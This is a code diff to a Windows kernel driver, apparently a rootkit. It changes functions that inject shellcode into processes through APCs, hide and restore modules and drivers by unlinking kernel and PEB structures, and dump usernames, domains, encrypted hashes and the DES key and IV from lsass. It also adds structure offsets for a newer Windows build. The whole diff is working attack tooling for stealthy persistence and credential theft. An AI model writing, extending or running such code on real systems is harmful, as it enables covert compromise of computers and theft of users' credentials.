@@ -261,6 +261,9 @@ NTSTATUS MemoryHandler::InjectShellcodeAPC(_In_ IoctlShellcodeInfo& shellcodeInf
 	PETHREAD targetThread = NULL;
 	PKAPC shellcodeApc = NULL;
 	PKAPC prepareApc = NULL;
+	bool shellcodeQueued = false;
+	bool prepareQueued = false;
+	PVOID remoteParameters[3]{};
 	PVOID remoteAddress = NULL;
 	NTSTATUS status = STATUS_SUCCESS;
 	PVOID remoteData = NULL;
@@ -307,10 +310,29 @@ NTSTATUS MemoryHandler::InjectShellcodeAPC(_In_ IoctlShellcodeInfo& shellcodeInf
 
 		dataSize = isInjectedDll ? shellcodeInformation.Parameter1Size : shellcodeInformation.ShellcodeSize;
 		remoteData = isInjectedDll ? shellcodeInformation.Parameter1 : shellcodeInformation.Shellcode;
-		status = WriteProcessMemory(remoteData, targetProcess, remoteAddress, dataSize, UserMode);
+		status = WriteProcessMemory(remoteData, targetProcess, remoteAddress, dataSize,
+			isInjectedDll ? UserMode : KernelMode);
 
 		if (!NT_SUCCESS(status))
 			break;
+		if (!isInjectedDll) {
+			PVOID parameters[] = { shellcodeInformation.Parameter1, shellcodeInformation.Parameter2,
+				shellcodeInformation.Parameter3 };
+			SIZE_T parameterSizes[] = { shellcodeInformation.Parameter1Size,
+				shellcodeInformation.Parameter2Size, shellcodeInformation.Parameter3Size };
+			for (SIZE_T i = 0; i < RTL_NUMBER_OF(parameters); ++i) {
+				if (!parameterSizes[i]) continue;
+				if (!parameters[i]) { status = STATUS_INVALID_PARAMETER; break; }
+				SIZE_T allocationSize = parameterSizes[i];
+				status = ZwAllocateVirtualMemory(hProcess, &remoteParameters[i], 0,
+					&allocationSize, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
+				if (!NT_SUCCESS(status)) break;
+				status = WriteProcessMemory(parameters[i], targetProcess, remoteParameters[i],
+					parameterSizes[i], KernelMode);
+				if (!NT_SUCCESS(status)) break;
+			}
+			if (!NT_SUCCESS(status)) break;
+		}
 
 		// Create and execute the APCs.
 		shellcodeApc = AllocateMemory<PKAPC>(sizeof(KAPC), false);
@@ -327,17 +349,19 @@ NTSTATUS MemoryHandler::InjectShellcodeAPC(_In_ IoctlShellcodeInfo& shellcodeInf
 				NULL, static_cast<PKNORMAL_ROUTINE>(shellcodeInformation.Shellcode), UserMode, remoteAddress);
 		else
 			KeInitializeApc(shellcodeApc, targetThread, OriginalApcEnvironment, static_cast<PKKERNEL_ROUTINE>(&ApcInjectionCallback), 
-				NULL, static_cast<PKNORMAL_ROUTINE>(remoteAddress), UserMode, shellcodeInformation.Parameter1);
+				NULL, static_cast<PKNORMAL_ROUTINE>(remoteAddress), UserMode, remoteParameters[0]);
 
-		if (!KeInsertQueueApc(shellcodeApc, shellcodeInformation.Parameter2, shellcodeInformation.Parameter3, FALSE)) {
+		if (!KeInsertQueueApc(shellcodeApc, remoteParameters[1], remoteParameters[2], FALSE)) {
 			status = STATUS_UNSUCCESSFUL;
 			break;
 		}
+		shellcodeQueued = true;
 
 		if (!KeInsertQueueApc(prepareApc, NULL, NULL, FALSE)) {
 			status = STATUS_UNSUCCESSFUL;
 			break;
 		}
+		prepareQueued = true;
 
 		if (PsIsThreadTerminating(targetThread))
 			status = STATUS_THREAD_IS_TERMINATING;
@@ -346,10 +370,22 @@ NTSTATUS MemoryHandler::InjectShellcodeAPC(_In_ IoctlShellcodeInfo& shellcodeInf
 
 
 	if (!NT_SUCCESS(status)) {
-		if (remoteAddress)
-			ZwFreeVirtualMemory(hProcess, &remoteAddress, &dataSize, MEM_DECOMMIT);
-		FreeVirtualMemory(prepareApc);
-		FreeVirtualMemory(shellcodeApc);
+		if (remoteAddress && !shellcodeQueued && hProcess) {
+			SIZE_T allocationSize = 0;
+			ZwFreeVirtualMemory(hProcess, &remoteAddress, &allocationSize, MEM_RELEASE);
+		}
+		if (!shellcodeQueued && hProcess) {
+			for (SIZE_T i = 0; i < RTL_NUMBER_OF(remoteParameters); ++i) {
+				if (remoteParameters[i]) {
+					SIZE_T allocationSize = 0;
+					ZwFreeVirtualMemory(hProcess, &remoteParameters[i], &allocationSize, MEM_RELEASE);
+				}
+			}
+		}
+		if (!prepareQueued)
+			FreeVirtualMemory(prepareApc);
+		if (!shellcodeQueued)
+			FreeVirtualMemory(shellcodeApc);
 	}
 
 	if (targetThread)
@@ -638,7 +674,8 @@ void MemoryHandler::RestoreModules(_In_ ULONG pid) {
 	HiddenModuleEntry* item = FindListEntry<HiddenItemsList, HiddenModuleEntry, ULONG>(hiddenModules, pid, finder);
 
 	while (item) {
-		RestoreModule(item);
+		if (!NT_SUCCESS(RestoreModule(item)))
+			break;
 		item = FindListEntry<HiddenItemsList, HiddenModuleEntry, ULONG>(hiddenModules, pid, finder);
 	}
 }
@@ -663,25 +700,46 @@ NTSTATUS MemoryHandler::RestoreModule(_In_ HiddenModuleEntry* moduleEntry) {
 
 	if (!moduleEntry)
 		return STATUS_INVALID_PARAMETER;
+	auto finder = [](_In_ const HiddenModuleEntry* item, _In_ HiddenModuleEntry* searched) {
+		return item == searched;
+	};
+	moduleEntry = ExtractListEntry<HiddenItemsList, HiddenModuleEntry, HiddenModuleEntry*>(
+		&hiddenModules, moduleEntry, finder);
+	if (!moduleEntry)
+		return STATUS_NOT_FOUND;
 	status = PsLookupProcessByProcessId(ULongToHandle(moduleEntry->Pid), &targetProcess);
 
-	if (!NT_SUCCESS(status))
-		return status;
-	status = RestorePebModule(targetProcess, moduleEntry);
-
 	if (!NT_SUCCESS(status)) {
-		ObDereferenceObject(targetProcess);
+		AddEntry<HiddenItemsList, HiddenModuleEntry>(&hiddenModules, moduleEntry);
 		return status;
 	}
+	if (!moduleEntry->PebRestored) {
+		status = RestorePebModule(targetProcess, moduleEntry);
+		if (!NT_SUCCESS(status)) {
+			ObDereferenceObject(targetProcess);
+			AddEntry<HiddenItemsList, HiddenModuleEntry>(&hiddenModules, moduleEntry);
+			return status;
+		}
+		moduleEntry->PebRestored = true;
+	}
 
-	if (NT_SUCCESS(status))
-		status = VadRestoreObject(targetProcess, moduleEntry->VadNode, moduleEntry->ModuleName);
+	if (NT_SUCCESS(status)) {
+		if (moduleEntry->VadNode->u.VadFlags.VadType == VadImageMap)
+			status = moduleEntry->VadModuleName ?
+				VadRestoreObject(targetProcess, moduleEntry->VadNode, moduleEntry->VadModuleName) : STATUS_SUCCESS;
+		else
+			status = VadRestoreObject(targetProcess, moduleEntry->VadNode, nullptr,
+				moduleEntry->OriginalVadProtection);
+	}
+	ObDereferenceObject(targetProcess);
+	if (!NT_SUCCESS(status)) {
+		AddEntry<HiddenItemsList, HiddenModuleEntry>(&hiddenModules, moduleEntry);
+		return status;
+	}
 	FreeVirtualMemory(moduleEntry->ModuleName);
 	FreeVirtualMemory(moduleEntry->VadModuleName);
 
-	if (IsValidListEntry(&moduleEntry->Entry) && !RemoveListEntry(&hiddenModules, moduleEntry))
-		status = STATUS_UNSUCCESSFUL;
-	ObDereferenceObject(targetProcess);
+	FreeVirtualMemory(moduleEntry);
 	return status;
 }
 
@@ -849,24 +907,28 @@ NTSTATUS MemoryHandler::HideDriver(_In_ wchar_t* driverPath) {
 _IRQL_requires_max_(APC_LEVEL)
 NTSTATUS MemoryHandler::UnhideDriver(_In_ wchar_t* driverPath) {
 	PKLDR_DATA_TABLE_ENTRY loadedModulesEntry = NULL;
-	NTSTATUS status = STATUS_SUCCESS;
-	HiddenDriverEntry* driverEntry = nullptr;
-
-	if (!FindHiddenDriver(driverPath, &driverEntry))
+	if (!driverPath || !IsValidPath(driverPath))
+		return STATUS_INVALID_PARAMETER;
+	auto finder = [](_In_ const HiddenDriverEntry* item, _In_ wchar_t* path) {
+		return _wcsicmp(item->DriverPath, path) == 0;
+	};
+	HiddenDriverEntry* driverEntry = ExtractListEntry<HiddenItemsList, HiddenDriverEntry, wchar_t*>(
+		&hiddenDrivers, driverPath, finder);
+	if (!driverEntry)
 		return STATUS_NOT_FOUND;
 
-	if (!ExAcquireResourceExclusiveLite(PsLoadedModuleResource, 1))
+	if (!ExAcquireResourceExclusiveLite(PsLoadedModuleResource, 1)) {
+		AddEntry<HiddenItemsList, HiddenDriverEntry>(&hiddenDrivers, driverEntry);
 		return STATUS_ABANDONED;
+	}
 
 	PLIST_ENTRY pListEntry = PsLoadedModuleList->InLoadOrderLinks.Flink;
 	loadedModulesEntry = CONTAINING_RECORD(pListEntry, KLDR_DATA_TABLE_ENTRY, InLoadOrderLinks);
 	InsertTailList(&loadedModulesEntry->InLoadOrderLinks, reinterpret_cast<PLIST_ENTRY>(driverEntry->OriginalEntry));
 
-	if (!RemoveListEntry(&hiddenDrivers, driverEntry))
-		status = STATUS_UNSUCCESSFUL;
-
 	ExReleaseResourceLite(PsLoadedModuleResource);
-	return status;
+	FreeVirtualMemory(driverEntry);
+	return STATUS_SUCCESS;
 }
 
 /*
@@ -1147,29 +1209,34 @@ NTSTATUS MemoryHandler::DumpCredentials(_Out_ IoctlCredentialsInfoSize* allocati
 * GetCredentialsSize is responsible for getting the required sizes for dumping credentials from lsass.
 * 
 * Parameters:
-* @credentialsSize [_Inout_ IoctlCredentialsSize*] -- Required information, contains the sizes to allocate for credentials buffer.
+* @credentialsSize [_Inout_ IoctlCredentialsSize*] -- Destination array for credential sizes.
+* @outputMode [_In_ KPROCESSOR_MODE] -- Destination pointer provenance.
+* @capacity [_In_ SIZE_T] -- Number of entries in the destination array.
 * 
 * Returns:
 * @status		   [NTSTATUS]					   -- Whether successfuly got the sizes or not.
 */
 _IRQL_requires_max_(APC_LEVEL)
-NTSTATUS MemoryHandler::GetCredentialsSize(_Inout_ IoctlCredentialsSize* credentialsSize) {
+NTSTATUS MemoryHandler::GetCredentialsSize(_Inout_ IoctlCredentialsSize* credentialsSize,
+	_In_ KPROCESSOR_MODE outputMode, _In_ SIZE_T capacity) {
 	if (!credentialsSize)
 		return STATUS_INVALID_PARAMETER;
+	AutoLock lock(cachedLsassInfo.Lock);
+	if (cachedLsassInfo.Count > MAXULONG / sizeof(IoctlCredentialsSize))
+		return STATUS_INTEGER_OVERFLOW;
+	if (capacity < cachedLsassInfo.Count)
+		return STATUS_BUFFER_TOO_SMALL;
 
 	MemoryGuard credentialGuard(credentialsSize,
 		static_cast<ULONG>(sizeof(IoctlCredentialsSize) * cachedLsassInfo.Count),
-		UserMode);
+		outputMode);
 
 	if (!credentialGuard.IsValid())
 		return STATUS_INVALID_PARAMETER;
 
-	for (ULONG i = 0; i < cachedLsassInfo.Count; i++) {
-		credentialsSize[i].DomainAllocSize = cachedLsassInfo.AllocationSize[i].DomainAllocSize;
-		credentialsSize[i].UsernameAllocSize = cachedLsassInfo.AllocationSize[i].UsernameAllocSize;
-		credentialsSize[i].EncryptedHashAllocSize = cachedLsassInfo.AllocationSize[i].EncryptedHashAllocSize;
-	}
-	return STATUS_SUCCESS;
+	return WriteProcessMemory(cachedLsassInfo.AllocationSize, PsGetCurrentProcess(),
+		credentialsSize, sizeof(IoctlCredentialsSize) * cachedLsassInfo.Count,
+		KernelMode, false, false);
 }
 
 /*
@@ -1332,96 +1399,81 @@ NTSTATUS MemoryHandler::GetLsassMetadata(_In_ ULONG lsassPid) {
 * GetCredentials is responsible for getting credentials from lsass.
 *
 * Parameters:
-* @credentials [_Inout_ IoctlCredentials*] -- Credential entry to get from the cachedLsassInfo.
+* @credentials [_Inout_ IoctlCredentialsInformation*] -- Caller-owned credential buffers.
+* @outputMode [_In_ KPROCESSOR_MODE] -- Destination pointer provenance.
 *
 * Returns:
 * @status	 [NTSTATUS]			 -- Whether successfuly sent or not.
 */
 _IRQL_requires_max_(APC_LEVEL)
-NTSTATUS MemoryHandler::GetCredentials(_Inout_ IoctlCredentialsInformation* credentials) {
-	SIZE_T bytesWritten = 0;
+NTSTATUS MemoryHandler::GetCredentials(_Inout_ IoctlCredentialsInformation* credentials,
+	_In_ KPROCESSOR_MODE outputMode) {
 	SIZE_T i = 0;
 	NTSTATUS status = STATUS_SUCCESS;
 	PEPROCESS currentProcess = PsGetCurrentProcess();
 
+	AutoLock lock(cachedLsassInfo.Lock);
+	if (cachedLsassInfo.Count > MAXULONG / sizeof(IoctlCredentials))
+		return STATUS_INTEGER_OVERFLOW;
 	if (!credentials ||
 		credentials->Count != cachedLsassInfo.Count ||
 		credentials->DesKey.Size != cachedLsassInfo.DesKey.Size ||
 		credentials->Iv.Size != cachedLsassInfo.Iv.Size)
 		return STATUS_INVALID_PARAMETER;
-	AutoLock lock(cachedLsassInfo.Lock);
-
-	MemoryGuard desKeyGuard(credentials->DesKey.Data, cachedLsassInfo.DesKey.Size, UserMode);
-	MemoryGuard ivGuard(credentials->Iv.Data, cachedLsassInfo.Iv.Size, UserMode);
+	MemoryGuard desKeyGuard(credentials->DesKey.Data, cachedLsassInfo.DesKey.Size, outputMode);
+	MemoryGuard ivGuard(credentials->Iv.Data, cachedLsassInfo.Iv.Size, outputMode);
 	MemoryGuard credentialGuard(credentials->Creds, 
 		static_cast<ULONG>(sizeof(IoctlCredentials) * cachedLsassInfo.Count), 
-		UserMode);
+		outputMode);
 
 	if (!desKeyGuard.IsValid() || !credentialGuard.IsValid() || !ivGuard.IsValid())
 		return STATUS_INVALID_ADDRESS;
+	MemoryAllocator<IoctlCredentials*> captured(credentials->Count * sizeof(IoctlCredentials));
+	if (!captured.IsValid()) return STATUS_INSUFFICIENT_RESOURCES;
+	status = captured.CopyData(credentials->Creds, credentials->Count * sizeof(IoctlCredentials));
+	if (!NT_SUCCESS(status)) return status;
+	for (SIZE_T index = 0; index < credentials->Count; ++index) {
+		if (captured.Get()[index].Username.MaximumLength < cachedLsassInfo.Creds[index].Username.MaximumLength ||
+			captured.Get()[index].Domain.MaximumLength < cachedLsassInfo.Creds[index].Domain.MaximumLength ||
+			captured.Get()[index].EncryptedHash.MaximumLength < cachedLsassInfo.Creds[index].EncryptedHash.MaximumLength)
+			return STATUS_BUFFER_TOO_SMALL;
+	}
 
-	status = MmCopyVirtualMemory(currentProcess, 
-		cachedLsassInfo.DesKey.Data,
-		currentProcess, 
-		credentials->DesKey.Data, 
-		cachedLsassInfo.DesKey.Size, 
-		KernelMode, 
-		&bytesWritten);
+	status = WriteProcessMemory(cachedLsassInfo.DesKey.Data, currentProcess, credentials->DesKey.Data, cachedLsassInfo.DesKey.Size, KernelMode, false, false);
 
 	if (!NT_SUCCESS(status))
 		return status;
 
-	status = MmCopyVirtualMemory(currentProcess, 
-		cachedLsassInfo.Iv.Data,
-		currentProcess, 
-		credentials->Iv.Data, 
-		cachedLsassInfo.Iv.Size, 
-		KernelMode, 
-		&bytesWritten);
+	status = WriteProcessMemory(cachedLsassInfo.Iv.Data, currentProcess, credentials->Iv.Data, cachedLsassInfo.Iv.Size, KernelMode, false, false);
 
 	if (!NT_SUCCESS(status))
 		return status;
 
 	for (i = 0; i < credentials->Count; i++) {
-		credentials->Creds[i].Username.Length = cachedLsassInfo.Creds[i].Username.Length;
-		credentials->Creds[i].Username.MaximumLength = cachedLsassInfo.Creds[i].Username.MaximumLength;
+		captured.Get()[i].Username.Length = cachedLsassInfo.Creds[i].Username.Length;
+		captured.Get()[i].Username.MaximumLength = cachedLsassInfo.Creds[i].Username.MaximumLength;
 
-		status = MmCopyVirtualMemory(currentProcess, 
-			cachedLsassInfo.Creds[i].Username.Buffer,
-			currentProcess, 
-			credentials->Creds[i].Username.Buffer, 
-			cachedLsassInfo.Creds[i].Username.MaximumLength,
-			KernelMode, 
-			&bytesWritten);
+		status = WriteProcessMemory(cachedLsassInfo.Creds[i].Username.Buffer, currentProcess, captured.Get()[i].Username.Buffer, cachedLsassInfo.Creds[i].Username.MaximumLength, KernelMode, false, false);
 
 		if (!NT_SUCCESS(status))
 			break;
-		credentials->Creds[i].Domain.Length = cachedLsassInfo.Creds[i].Domain.Length;
-		credentials->Creds[i].Domain.MaximumLength = cachedLsassInfo.Creds[i].Domain.MaximumLength;
+		captured.Get()[i].Domain.Length = cachedLsassInfo.Creds[i].Domain.Length;
+		captured.Get()[i].Domain.MaximumLength = cachedLsassInfo.Creds[i].Domain.MaximumLength;
 
-		status = MmCopyVirtualMemory(currentProcess, 
-			cachedLsassInfo.Creds[i].Domain.Buffer,
-			currentProcess, 
-			credentials->Creds[i].Domain.Buffer, 
-			cachedLsassInfo.Creds[i].Domain.MaximumLength,
-			KernelMode, 
-			&bytesWritten);
+		status = WriteProcessMemory(cachedLsassInfo.Creds[i].Domain.Buffer, currentProcess, captured.Get()[i].Domain.Buffer, cachedLsassInfo.Creds[i].Domain.MaximumLength, KernelMode, false, false);
 
 		if (!NT_SUCCESS(status))
 			break;
-		credentials->Creds[i].EncryptedHash.Length = cachedLsassInfo.Creds[i].EncryptedHash.Length;
-		credentials->Creds[i].EncryptedHash.MaximumLength = cachedLsassInfo.Creds[i].EncryptedHash.MaximumLength;
+		captured.Get()[i].EncryptedHash.Length = cachedLsassInfo.Creds[i].EncryptedHash.Length;
+		captured.Get()[i].EncryptedHash.MaximumLength = cachedLsassInfo.Creds[i].EncryptedHash.MaximumLength;
 
-		status = MmCopyVirtualMemory(currentProcess, 
-			cachedLsassInfo.Creds[i].EncryptedHash.Buffer,
-			currentProcess, 
-			credentials->Creds[i].EncryptedHash.Buffer, 
-			cachedLsassInfo.Creds[i].EncryptedHash.MaximumLength,
-			KernelMode, 
-			&bytesWritten);
+		status = WriteProcessMemory(cachedLsassInfo.Creds[i].EncryptedHash.Buffer, currentProcess, captured.Get()[i].EncryptedHash.Buffer, cachedLsassInfo.Creds[i].EncryptedHash.MaximumLength, KernelMode, false, false);
 
 		if (!NT_SUCCESS(status))
 			break;
+		status = WriteProcessMemory(&captured.Get()[i], currentProcess,
+			&credentials->Creds[i], sizeof(IoctlCredentials), KernelMode, false, false);
+		if (!NT_SUCCESS(status)) break;
 	}
 	if (!NT_SUCCESS(status))
 		return status;
@@ -1846,6 +1898,7 @@ bool MemoryHandler::AddHiddenModule(_Inout_ HiddenModuleEntry& item) {
 	entry->VadModuleName = item.VadModuleName;
 	entry->Pid = item.Pid;
 	entry->OriginalVadProtection = item.OriginalVadProtection;
+	entry->PebRestored = item.PebRestored;
 	entry->OriginalEntry = item.OriginalEntry;
 	entry->VadNode = item.VadNode;
 	entry->Links.HashLinks = item.Links.HashLinks;
@@ -1977,6 +2030,7 @@ ULONG MemoryHandler::GetVadRootOffset() const {
 		break;
 	case WIN_11_24H2:
 	case WIN_11_25H2:
+	case WIN_11_26H2:
 		vadRootOffset = 0x558;
 		break;
 	default:
@@ -1989,13 +2043,13 @@ ULONG MemoryHandler::GetVadRootOffset() const {
 
 /*
 * Description:
-* GetPageCommitmentLockOffset is responsible for getting the PageCommitmentLock offset depends on the windows version.
+* GetPageCommitmentLockOffset is responsible for getting the PageTableCommitmentLock offset depends on the windows version.
 * 
 * Parameters:
 * There are no parameters.
 * 
 * Returns:
-* @pageCommitmentLockOffset [ULONG] -- Offset of PageCommitmentLock.
+* @pageCommitmentLockOffset [ULONG] -- Offset of PageTableCommitmentLock.
 */
 _IRQL_requires_max_(APC_LEVEL)
 ULONG MemoryHandler::GetPageCommitmentLockOffset() const {
@@ -2020,6 +2074,7 @@ ULONG MemoryHandler::GetPageCommitmentLockOffset() const {
 		break;
 	case WIN_11_24H2:
 	case WIN_11_25H2:
+	case WIN_11_26H2:
 		pageCommitmentLockOffset = 0x260;
 		break;
 	default:
